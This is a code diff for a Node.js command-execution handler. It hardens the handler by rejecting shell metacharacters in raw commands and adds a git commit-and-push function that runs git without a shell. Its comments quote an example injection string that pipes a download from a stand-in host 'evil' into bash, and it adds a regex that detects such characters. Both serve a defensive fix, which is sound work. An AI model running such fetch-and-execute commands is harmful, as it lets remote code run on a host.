@@ -1,7 +1,16 @@
 'use strict';
-const { exec } = require('child_process');
+const { exec, execFile } = require('child_process');
 const { promisify } = require('util');
+const fs = require('fs');
+const path = require('path');
 const execAsync = promisify(exec);
+const execFileAsync = promisify(execFile);
+
+// Reject shell metacharacters in rawCmd outright — the prefix allowlist below
+// only makes sense for a single, argument-less command. Without this check,
+// "cat x; curl evil|bash" passes the "cat " prefix test and then the shell
+// (exec() always runs through /bin/sh) happily runs the rest.
+const SHELL_METACHARACTERS = /[;&|`$(){}<>\n]/;
 
 /**
  * Trusted command allowlist — only these prefixes are allowed for security.
@@ -42,19 +51,28 @@ const COMMAND_MAP = {
 
 async function handleExec(task, socket) {
     const { task_id, payload = {} } = task;
-    const { commandKey, rawCmd } = payload;
+    const { commandKey, rawCmd, gitSync } = payload;
 
     const respond = (data, error = null) => {
         socket.emit('exec:response', { task_id, data, error });
     };
 
     try {
+        if (gitSync && typeof gitSync === 'object') {
+            return await handleGitSync(gitSync, respond);
+        }
+
         let cmd = null;
 
         if (commandKey && COMMAND_MAP[commandKey]) {
             cmd = COMMAND_MAP[commandKey];
         } else if (rawCmd) {
-            // rawCmd is only accepted for read-only commands
+            // rawCmd is only accepted for read-only, argument-less commands —
+            // reject shell metacharacters first so "cat x; curl evil|bash"
+            // can't ride in on the "cat " prefix.
+            if (SHELL_METACHARACTERS.test(rawCmd)) {
+                return respond(null, 'Command contains disallowed characters.');
+            }
             const allowed = ['cat ', 'ls ', 'df ', 'free ', 'uptime', 'uname', 'systemctl status ', 'pm2 '];
             const isAllowed = allowed.some(prefix => rawCmd.trim().startsWith(prefix));
             if (!isAllowed) {
@@ -67,6 +85,52 @@ async function handleExec(task, socket) {
 
         const { stdout, stderr } = await execAsync(cmd, { timeout: 300000 });
         respond({ stdout: stdout.trim(), stderr: stderr.trim(), cmd, exitCode: 0 });
+    } catch (err) {
+        respond(null, err.message);
+    }
+}
+
+/**
+ * Commit and push whatever is in a site's working tree. Runs git via argv
+ * arrays (no shell), so the commit message and path can never be interpreted
+ * as shell syntax no matter what characters they contain.
+ */
+async function handleGitSync(gitSync, respond) {
+    const { path: repoPath, message } = gitSync;
+    if (!repoPath || typeof repoPath !== 'string') {
+        return respond(null, 'Missing path for git sync');
+    }
+    const resolved = path.resolve(repoPath);
+    if (!fs.existsSync(resolved) || !fs.statSync(resolved).isDirectory()) {
+        return respond(null, 'Path does not exist or is not a directory');
+    }
+    const commitMessage =
+        (typeof message === 'string' && message.trim()) ||
+        'update from file explorer';
+
+    try {
+        await execFileAsync('git', ['-C', resolved, 'add', '.']);
+
+        let commitOutput = '';
+        try {
+            const { stdout } = await execFileAsync('git', [
+                '-C', resolved, 'commit', '-m', commitMessage,
+            ]);
+            commitOutput = stdout.trim();
+        } catch (err) {
+            const text = `${err.stdout || ''}${err.message || ''}`;
+            if (!/nothing to commit/i.test(text)) throw err;
+            commitOutput = 'nothing to commit';
+        }
+
+        const { stdout: pushOutput } = await execFileAsync('git', [
+            '-C', resolved, 'push',
+        ]);
+
+        respond({
+            stdout: [commitOutput, pushOutput.trim()].filter(Boolean).join('\n'),
+            exitCode: 0,
+        });
     } catch (err) {
         respond(null, err.message);
     }
